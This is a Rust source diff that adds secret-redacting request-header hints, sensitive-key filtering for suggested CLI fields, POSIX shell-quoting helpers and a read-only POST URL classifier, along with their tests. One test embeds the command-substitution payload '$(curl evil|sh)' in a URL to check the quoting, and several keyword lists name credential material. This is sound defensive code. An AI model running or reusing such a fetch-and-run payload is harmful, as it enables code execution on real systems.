@@ -12,6 +12,17 @@ pub const MAX_NETWORK_TOTAL_BUFFER_BYTES: usize = 16 * 1024 * 1024;
 const MAX_URL_QUERY_VALUE_CHARS: usize = 128;
 const MAX_SHAPE_KEY_CHARS: usize = 64;
 const SHAPE_TRUNCATION_SENTINEL_RESERVE: usize = 48;
+pub const MAX_CAPTURED_HEADER_NAMES: usize = 12;
+const MAX_HEADER_TOKEN_CHARS: usize = 64;
+
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct RequestHeaderHints {
+    pub had_auth: bool,
+    pub auth_header_names: Vec<String>,
+    pub auth_scheme: Option<String>,
+    pub custom_header_names: Vec<String>,
+    pub content_type: Option<String>,
+}
 
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct NetworkEntry {
@@ -28,6 +39,14 @@ pub struct NetworkEntry {
     pub error_text: Option<String>,
     pub encoded_data_length: Option<u64>,
     pub request_had_auth: bool,
+    /// Strictly validated lowercase auth header names (names only, zero values, <= 12 items).
+    pub request_auth_header_names: Vec<String>,
+    /// Strict public allowlist scheme parsed from `Authorization` prefix (never secret values).
+    pub request_auth_scheme: Option<String>,
+    /// Strictly validated lowercase non-auth `x-*` / `api-*` header names (names only, <= 12 items).
+    pub request_custom_header_names: Vec<String>,
+    /// Sanitized MIME essence from `Content-Type` header before `;`.
+    pub request_content_type: Option<String>,
     /// Strict deduplicated allowlist of non-sensitive response metadata headers (<= 9 entries).
     pub safe_response_headers: Vec<(String, String)>,
 }
@@ -59,11 +78,17 @@ impl Default for ShapeOptions {
     }
 }
 
-#[derive(Debug, Clone, PartialEq, Eq)]
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
 pub struct ShapeResult {
     pub entries: Vec<(String, String)>,
     pub truncated: bool,
     pub used_bytes: usize,
+}
+
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct CliProjectionHint {
+    pub root: Option<String>,
+    pub pick: Vec<String>,
 }
 
 /// Zero-allocation ASCII case-insensitive substring check.
@@ -197,6 +222,7 @@ pub fn extract_safe_response_headers(
 
 /// Detect whether any request header carries authentication / session material without allocating
 /// or storing any header values.
+#[cfg(test)]
 pub fn headers_contain_auth(headers_obj: &serde_json::Map<String, Value>) -> bool {
     const AUTH_NEEDLES: &[&[u8]] = &[
         b"auth",
@@ -217,6 +243,152 @@ pub fn headers_contain_auth(headers_obj: &serde_json::Map<String, Value>) -> boo
             .iter()
             .any(|needle| contains_ascii_ignore_case(trimmed, needle))
     })
+}
+
+fn is_safe_header_name(name: &str) -> bool {
+    !name.is_empty()
+        && name.len() <= MAX_HEADER_TOKEN_CHARS
+        && name
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || b == b'-' || b == b'_')
+}
+
+fn header_name_is_auth(lower_name: &str) -> bool {
+    const AUTH_NEEDLES: &[&[u8]] = &[
+        b"auth",
+        b"cookie",
+        b"token",
+        b"csrf",
+        b"xsrf",
+        b"api-key",
+        b"apikey",
+        b"api_key",
+        b"session",
+        b"secret",
+        b"signature",
+    ];
+    AUTH_NEEDLES
+        .iter()
+        .any(|needle| contains_ascii_ignore_case(lower_name, needle))
+}
+
+fn classify_auth_scheme(raw_value: &str) -> Option<&'static str> {
+    let token = raw_value.split_whitespace().next().unwrap_or("");
+    if token.is_empty() {
+        return None;
+    }
+    if token.eq_ignore_ascii_case("bearer") {
+        Some("Bearer")
+    } else if token.eq_ignore_ascii_case("basic") {
+        Some("Basic")
+    } else if token.eq_ignore_ascii_case("digest") {
+        Some("Digest")
+    } else if token.eq_ignore_ascii_case("token") {
+        Some("Token")
+    } else if token.eq_ignore_ascii_case("apikey") || token.eq_ignore_ascii_case("api-key") {
+        Some("APIKey")
+    } else {
+        Some("Custom")
+    }
+}
+
+fn push_sorted_capped(target: &mut Vec<String>, item: String, cap: usize) {
+    if item.is_empty() || target.len() >= cap && !target.iter().any(|x| x == &item) {
+        return;
+    }
+    if !target.iter().any(|x| x == &item) {
+        target.push(item);
+        target.sort();
+        if target.len() > cap {
+            target.truncate(cap);
+        }
+    }
+}
+
+/// Extract strictly zero-secret request header hints (header names, public auth scheme prefix,
+/// non-auth custom `x-*`/`api-*` header names, and sanitized `Content-Type` essence).
+pub fn extract_request_header_hints(
+    headers_obj: &serde_json::Map<String, Value>,
+) -> RequestHeaderHints {
+    let mut hints = RequestHeaderHints::default();
+    for (k, v) in headers_obj {
+        let trimmed_k = k.trim();
+        if !is_safe_header_name(trimmed_k) {
+            continue;
+        }
+        let lower_k = trimmed_k.to_ascii_lowercase();
+        if header_name_is_auth(&lower_k) {
+            hints.had_auth = true;
+            push_sorted_capped(&mut hints.auth_header_names, lower_k.clone(), MAX_CAPTURED_HEADER_NAMES);
+            if lower_k == "authorization" && hints.auth_scheme.is_none() {
+                if let Some(raw_val) = v.as_str() {
+                    if let Some(scheme) = classify_auth_scheme(raw_val) {
+                        hints.auth_scheme = Some(scheme.to_string());
+                    }
+                }
+            }
+        } else if (lower_k.starts_with("x-") || lower_k.starts_with("api-"))
+            && !lower_k.starts_with("sec-")
+        {
+            push_sorted_capped(
+                &mut hints.custom_header_names,
+                lower_k,
+                MAX_CAPTURED_HEADER_NAMES,
+            );
+        } else if lower_k == "content-type" && hints.content_type.is_none() {
+            if let Some(raw_ct) = v.as_str() {
+                let essence = raw_ct.split(';').next().unwrap_or("").trim();
+                if !essence.is_empty() {
+                    hints.content_type = Some(sanitize_inline(essence, MAX_HEADER_TOKEN_CHARS));
+                }
+            }
+        }
+    }
+    hints
+}
+
+pub fn merge_hints_into(dst: &mut RequestHeaderHints, src: &RequestHeaderHints) {
+    dst.had_auth |= src.had_auth;
+    for name in &src.auth_header_names {
+        push_sorted_capped(&mut dst.auth_header_names, name.clone(), MAX_CAPTURED_HEADER_NAMES);
+    }
+    if dst.auth_scheme.is_none() {
+        dst.auth_scheme = src.auth_scheme.clone();
+    }
+    for name in &src.custom_header_names {
+        push_sorted_capped(
+            &mut dst.custom_header_names,
+            name.clone(),
+            MAX_CAPTURED_HEADER_NAMES,
+        );
+    }
+    if dst.content_type.is_none() {
+        dst.content_type = src.content_type.clone();
+    }
+}
+
+pub fn merge_request_header_hints(entry: &mut NetworkEntry, hints: &RequestHeaderHints) {
+    entry.request_had_auth |= hints.had_auth;
+    for name in &hints.auth_header_names {
+        push_sorted_capped(
+            &mut entry.request_auth_header_names,
+            name.clone(),
+            MAX_CAPTURED_HEADER_NAMES,
+        );
+    }
+    if entry.request_auth_scheme.is_none() {
+        entry.request_auth_scheme = hints.auth_scheme.clone();
+    }
+    for name in &hints.custom_header_names {
+        push_sorted_capped(
+            &mut entry.request_custom_header_names,
+            name.clone(),
+            MAX_CAPTURED_HEADER_NAMES,
+        );
+    }
+    if entry.request_content_type.is_none() {
+        entry.request_content_type = hints.content_type.clone();
+    }
 }
 
 fn is_sensitive_query_key(key: &str) -> bool {
@@ -883,6 +1055,339 @@ pub fn format_shape_lines(shape: &ShapeResult) -> String {
     out.trim_end().to_string()
 }
 
+fn is_safe_pick_key(key: &str) -> bool {
+    if key.is_empty()
+        || key.len() > 48
+        || !key
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || b == b'_' || b == b'-')
+    {
+        return false;
+    }
+    if sanitize_shape_key(key) == "[REDACTED_KEY]" {
+        return false;
+    }
+    const SENSITIVE_PICK_NEEDLES: &[&str] = &[
+        "token",
+        "secret",
+        "password",
+        "passwd",
+        "pwd",
+        "cookie",
+        "auth",
+        "jwt",
+        "session",
+        "email",
+        "phone",
+        "mobile",
+        "address",
+        "ssn",
+        "card",
+        "credential",
+        "private",
+        "signature",
+        "apikey",
+        "api_key",
+        "api-key",
+        "csrf",
+        "xsrf",
+        "salt",
+        "hash",
+    ];
+    let lower = key.to_ascii_lowercase();
+    !SENSITIVE_PICK_NEEDLES.iter().any(|n| lower.contains(n))
+}
+
+fn is_scalar_json(value: &Value) -> bool {
+    matches!(value, Value::String(_) | Value::Number(_) | Value::Bool(_))
+}
+
+fn pick_field_priority(field: &str) -> (u8, &str) {
+    let leaf = field.rsplit('.').next().unwrap_or(field).to_ascii_lowercase();
+    let rank = match leaf.as_str() {
+        "id" => 0,
+        "name" | "title" => 1,
+        "status" | "state" => 2,
+        "slug" | "login" => 3,
+        "type" | "category" => 4,
+        "url" => 5,
+        "price" | "amount" | "currency" => 6,
+        "views" | "view_count" | "digg_count" | "count" | "stargazers_count" => 7,
+        "created_at" | "updated_at" | "ctime" | "mtime" => 8,
+        _ if leaf.ends_with("_id") || leaf.ends_with("id") => 9,
+        _ if leaf.ends_with("_count") || leaf.ends_with("count") => 10,
+        _ => 20,
+    };
+    (rank, field)
+}
+
+fn collection_key_rank(key: &str) -> u8 {
+    let lower = key.to_ascii_lowercase();
+    match lower.as_str() {
+        "items" | "list" | "results" | "records" => 0,
+        "data" | "nodes" | "rows" => 1,
+        "topics" | "articles" | "entries" | "products" | "orders" | "events" => 2,
+        _ => 10,
+    }
+}
+
+fn find_primary_object_array<'a>(
+    root_val: &'a Value,
+) -> Option<(Option<String>, &'a serde_json::Map<String, Value>)> {
+    if let Value::Array(arr) = root_val {
+        if let Some(Value::Object(obj)) = arr.first() {
+            return Some((None, obj));
+        }
+        return None;
+    }
+    let Value::Object(_) = root_val else {
+        return None;
+    };
+
+    type ScoreKey = (u8, usize, std::cmp::Reverse<usize>, String);
+    let mut queue = std::collections::VecDeque::new();
+    queue.push_back((String::new(), root_val, 0usize));
+    let mut best: Option<(ScoreKey, &'a serde_json::Map<String, Value>)> = None;
+
+    while let Some((prefix, node, depth)) = queue.pop_front() {
+        let Value::Object(map) = node else {
+            continue;
+        };
+        for (k, v) in map {
+            if !is_safe_pick_key(k) {
+                continue;
+            }
+            let dot_path = if prefix.is_empty() {
+                k.clone()
+            } else {
+                format!("{}.{}", prefix, k)
+            };
+            match v {
+                Value::Array(arr) => {
+                    if let Some(Value::Object(first_obj)) = arr.first() {
+                        let score = (
+                            collection_key_rank(k),
+                            depth + 1,
+                            std::cmp::Reverse(arr.len()),
+                            dot_path.clone(),
+                        );
+                        if best.as_ref().is_none_or(|(b_score, _)| score < *b_score) {
+                            best = Some((score, first_obj));
+                        }
+                    }
+                }
+                Value::Object(_) if depth + 1 < 3 => {
+                    queue.push_back((dot_path, v, depth + 1));
+                }
+                _ => {}
+            }
+        }
+    }
+
+    best.map(|((_, _, _, path), obj)| (Some(path), obj))
+}
+
+fn preferred_nested_object_rank(key: &str) -> u8 {
+    let lower = key.to_ascii_lowercase();
+    match lower.as_str() {
+        "article_info" | "info" | "item" | "article" => 0,
+        "user" | "owner" | "author" | "stats" | "meta" => 1,
+        _ => 5,
+    }
+}
+
+/// Infer non-sensitive `--root` and up to 5 `--pick` scalar field names from a parsed JSON body.
+/// Strictly returns key/path identifiers only — zero raw JSON string values are ever emitted.
+pub fn suggest_cli_projection(value: &Value) -> CliProjectionHint {
+    let (root, target_opt) = if let Some((r, obj)) = find_primary_object_array(value) {
+        (r, Some(obj))
+    } else if let Value::Object(map) = value {
+        if let Some(Value::Object(data_obj)) = map.get("data").filter(|v| {
+            v.as_object().is_some_and(|m| !m.is_empty())
+        }) {
+            (Some("data".to_string()), Some(data_obj))
+        } else if let Some(Value::Object(res_obj)) = map.get("result").filter(|v| {
+            v.as_object().is_some_and(|m| !m.is_empty())
+        }) {
+            (Some("result".to_string()), Some(res_obj))
+        } else {
+            (None, Some(map))
+        }
+    } else {
+        (None, None)
+    };
+
+    let Some(target) = target_opt else {
+        return CliProjectionHint {
+            root,
+            pick: Vec::new(),
+        };
+    };
+
+    let mut candidates: Vec<String> = target
+        .iter()
+        .filter_map(|(k, v)| {
+            if is_safe_pick_key(k) && is_scalar_json(v) {
+                Some(k.clone())
+            } else {
+                None
+            }
+        })
+        .collect();
+
+    if candidates.len() < 3 {
+        let mut nested_objs: Vec<(&String, &serde_json::Map<String, Value>)> = target
+            .iter()
+            .filter_map(|(k, v)| {
+                if is_safe_pick_key(k) {
+                    v.as_object().map(|m| (k, m))
+                } else {
+                    None
+                }
+            })
+            .collect();
+        nested_objs.sort_by_key(|(k, _)| (preferred_nested_object_rank(k), (*k).clone()));
+        for (parent_k, child_map) in nested_objs {
+            for (ck, cv) in child_map {
+                if is_safe_pick_key(ck) && is_scalar_json(cv) {
+                    candidates.push(format!("{}.{}", parent_k, ck));
+                }
+            }
+        }
+    }
+
+    candidates.sort_by(|a, b| pick_field_priority(a).cmp(&pick_field_priority(b)));
+    candidates.dedup();
+    candidates.truncate(5);
+
+    CliProjectionHint {
+        root,
+        pick: candidates,
+    }
+}
+
+/// Wrap `raw` in POSIX single quotes (`'...'`), escaping internal `'` as `'\''`.
+pub fn shell_single_quote(raw: &str) -> String {
+    let mut out = String::with_capacity(raw.len() + 4);
+    out.push('\'');
+    for ch in raw.chars() {
+        if ch == '\'' {
+            out.push_str("'\\''");
+        } else {
+            out.push(ch);
+        }
+    }
+    out.push('\'');
+    out
+}
+
+/// Safe bare CLI token containing only `[A-Za-z0-9_.,-]`.
+pub fn is_safe_cli_bare_token(raw: &str) -> bool {
+    !raw.is_empty()
+        && raw
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'-' | b'.' | b','))
+}
+
+pub fn shell_quote_if_needed(raw: &str) -> String {
+    if is_safe_cli_bare_token(raw) {
+        raw.to_string()
+    } else {
+        shell_single_quote(raw)
+    }
+}
+
+/// Conservative classifier for whether a POST URL path clearly represents a read-only search/query
+/// endpoint rather than a mutating action or telemetry beacon.
+pub fn url_looks_like_readonly_query_post(redacted_url: &str) -> bool {
+    let without_scheme = redacted_url
+        .split_once("://")
+        .map_or(redacted_url, |(_, rest)| rest);
+    let path_start = without_scheme.find('/').map_or("", |idx| &without_scheme[idx..]);
+    let path_no_q = path_start.split_once('?').map_or(path_start, |(p, _)| p);
+    let path_clean = path_no_q
+        .split_once('#')
+        .map_or(path_no_q, |(p, _)| p)
+        .to_ascii_lowercase();
+
+    const DENY_TOKENS: &[&str] = &[
+        "create",
+        "add",
+        "insert",
+        "update",
+        "edit",
+        "patch",
+        "put",
+        "delete",
+        "remove",
+        "drop",
+        "destroy",
+        "submit",
+        "send",
+        "post",
+        "pay",
+        "checkout",
+        "order",
+        "login",
+        "logout",
+        "signin",
+        "signout",
+        "register",
+        "signup",
+        "upload",
+        "track",
+        "telemetry",
+        "beacon",
+        "signal",
+        "signals",
+        "event",
+        "events",
+        "collect",
+        "log",
+        "logs",
+        "relay",
+        "write",
+        "save",
+        "mutate",
+    ];
+    const QUERY_TOKENS: &[&str] = &[
+        "graphql",
+        "gql",
+        "query",
+        "queries",
+        "search",
+        "list",
+        "feed",
+        "find",
+        "lookup",
+        "filter",
+        "aggregate",
+        "count",
+        "stats",
+        "metrics",
+        "report",
+        "reports",
+        "read",
+        "get",
+        "fetch",
+        "inspect",
+    ];
+
+    let mut has_query = false;
+    for tok in path_clean.split(['/', '_', '-', '.']) {
+        if tok.is_empty() {
+            continue;
+        }
+        if DENY_TOKENS.contains(&tok) {
+            return false;
+        }
+        if QUERY_TOKENS.contains(&tok) {
+            has_query = true;
+        }
+    }
+    has_query
+}
+
 /// Format a `browser_batch` failure message with an explicit write-safety non-replay warning
 /// whenever any mutating step was already dispatched (prevents accidental double-submit / double-post).
 pub fn format_batch_failure(
@@ -1212,6 +1717,164 @@ mod tests {
         assert!(matches!(
             sanitize_inline_cow("line1\nline2", 128),
             Cow::Owned(ref s) if s == "line1 line2"
+        ));
+    }
+
+    #[test]
+    fn extract_request_header_hints_redacts_secrets_allows_scheme_and_rejects_crlf() {
+        let headers = json!({
+            "Cookie": "sid=SUPER_COOKIE_SECRET_999",
+            "Authorization": "Bearer eyJsecret.jwt.token_payload",
+            "X-CSRF-Token": "csrf_secret_abc",
+            "X-Requested-With": "XMLHttpRequest",
+            "API-Version": "2026-10",
+            "Sec-Fetch-Mode": "cors",
+            "Content-Type": "application/json; charset=utf-8",
+            "X-Evil\nHeader": "should_be_ignored",
+            "X-Evil Heading #2": "should_also_be_ignored"
+        });
+        let map = headers.as_object().expect("headers map");
+        assert!(headers_contain_auth(map));
+        let hints = extract_request_header_hints(map);
+        assert!(hints.had_auth);
+        assert_eq!(hints.auth_scheme.as_deref(), Some("Bearer"));
+        assert_eq!(
+            hints.auth_header_names,
+            vec![
+                "authorization".to_string(),
+                "cookie".to_string(),
+                "x-csrf-token".to_string(),
+            ]
+        );
+        assert_eq!(
+            hints.custom_header_names,
+            vec!["api-version".to_string(), "x-requested-with".to_string()]
+        );
+        assert_eq!(hints.content_type.as_deref(), Some("application/json"));
+
+        let serialized = format!("{:?}", hints);
+        assert!(!serialized.contains("SUPER_COOKIE_SECRET_999"));
+        assert!(!serialized.contains("eyJsecret"));
+        assert!(!serialized.contains("csrf_secret_abc"));
+        assert!(!serialized.contains("XMLHttpRequest"));
+
+        // Custom unknown scheme maps safely to "Custom" without echoing token
+        let custom_map = json!({
+            "Authorization": "MyWeirdScheme raw_secret_xyz",
+            "Cookie": "a=b"
+        });
+        let custom_hints = extract_request_header_hints(custom_map.as_object().expect("map"));
+        assert_eq!(custom_hints.auth_scheme.as_deref(), Some("Custom"));
+        assert!(!format!("{:?}", custom_hints).contains("raw_secret_xyz"));
+
+        // Cap of 12 enforced cleanly on flood of headers
+        let mut flood = serde_json::Map::new();
+        for idx in 0..30 {
+            flood.insert(format!("X-Custom-{:02}", idx), json!("v"));
+            flood.insert(format!("X-Token-{:02}", idx), json!("s"));
+        }
+        let flood_hints = extract_request_header_hints(&flood);
+        assert_eq!(flood_hints.auth_header_names.len(), MAX_CAPTURED_HEADER_NAMES);
+        assert_eq!(flood_hints.custom_header_names.len(), MAX_CAPTURED_HEADER_NAMES);
+    }
+
+    #[test]
+    fn suggest_cli_projection_finds_collection_root_and_excludes_sensitive_keys() {
+        let wrapped = json!({
+            "ok": true,
+            "data": {
+                "items": [
+                    {
+                        "id": 101,
+                        "title": "SENSITIVE_ITEM_VALUE_NEVER_ECHO",
+                        "status": "open",
+                        "password_hash": "secret_hash",
+                        "email": "user@example.com",
+                        "access_token": "tok_xyz",
+                        "created_at": "2026-12-10T00:00:00Z"
+                    }
+                ]
+            }
+        });
+        let hint = suggest_cli_projection(&wrapped);
+        assert_eq!(hint.root.as_deref(), Some("data.items"));
+        assert!(hint.pick.contains(&"id".to_string()));
+        assert!(hint.pick.contains(&"title".to_string()));
+        assert!(hint.pick.contains(&"status".to_string()));
+        assert!(!hint.pick.iter().any(|k| k.contains("password") || k.contains("email") || k.contains("token")));
+        assert!(!format!("{:?}", hint).contains("SENSITIVE_ITEM_VALUE_NEVER_ECHO"));
+
+        // Nested 1-level schema like Juejin list responses
+        let nested = json!({
+            "err_no": 0,
+            "data": [
+                {
+                    "article_id": "741234",
+                    "article_info": {
+                        "title": "Nested Article Title",
+                        "view_count": 1200,
+                        "digg_count": 42,
+                        "user_token": "never_pick"
+                    }
+                }
+            ]
+        });
+        let nested_hint = suggest_cli_projection(&nested);
+        assert_eq!(nested_hint.root.as_deref(), Some("data"));
+        assert!(nested_hint.pick.contains(&"article_id".to_string()));
+        assert!(nested_hint.pick.contains(&"article_info.title".to_string()));
+        assert!(!nested_hint.pick.iter().any(|k| k.contains("token")));
+
+        // Top-level array response has no --root
+        let top_arr = json!([
+            { "id": 1, "name": "sessfork", "stargazers_count": 10 }
+        ]);
+        let arr_hint = suggest_cli_projection(&top_arr);
+        assert_eq!(arr_hint.root, None);
+        assert_eq!(
+            arr_hint.pick,
+            vec![
+                "id".to_string(),
+                "name".to_string(),
+                "stargazers_count".to_string(),
+            ]
+        );
+    }
+
+    #[test]
+    fn shell_single_quote_neutralizes_command_substitution_and_single_quotes() {
+        let evil_url = "https://x.com/a.json?q=$(curl evil|sh)&k='v'";
+        assert_eq!(
+            shell_single_quote(evil_url),
+            "'https://x.com/a.json?q=$(curl evil|sh)&k='\\''v'\\'''"
+        );
+        assert_eq!(
+            shell_quote_if_needed("authorization=Bearer:<ls_key>"),
+            "'authorization=Bearer:<ls_key>'"
+        );
+        assert_eq!(shell_quote_if_needed("id,title"), "id,title");
+    }
+
+    #[test]
+    fn readonly_query_post_classifier_allows_queries_and_blocks_telemetry_or_mutations() {
+        assert!(url_looks_like_readonly_query_post("https://api.example.com/graphql"));
+        assert!(url_looks_like_readonly_query_post(
+            "https://api.juejin.cn/content_api/v1/article/list"
+        ));
+        assert!(url_looks_like_readonly_query_post(
+            "https://api.example.com/v1/items/search"
+        ));
+        assert!(!url_looks_like_readonly_query_post(
+            "https://www.creem.io/api/user/device-signals"
+        ));
+        assert!(!url_looks_like_readonly_query_post(
+            "https://www.creem.io/relay-dNLr/e/?ip=0"
+        ));
+        assert!(!url_looks_like_readonly_query_post(
+            "https://api.example.com/api/items"
+        ));
+        assert!(!url_looks_like_readonly_query_post(
+            "https://api.example.com/v1/search/delete"
         ));
     }
 }
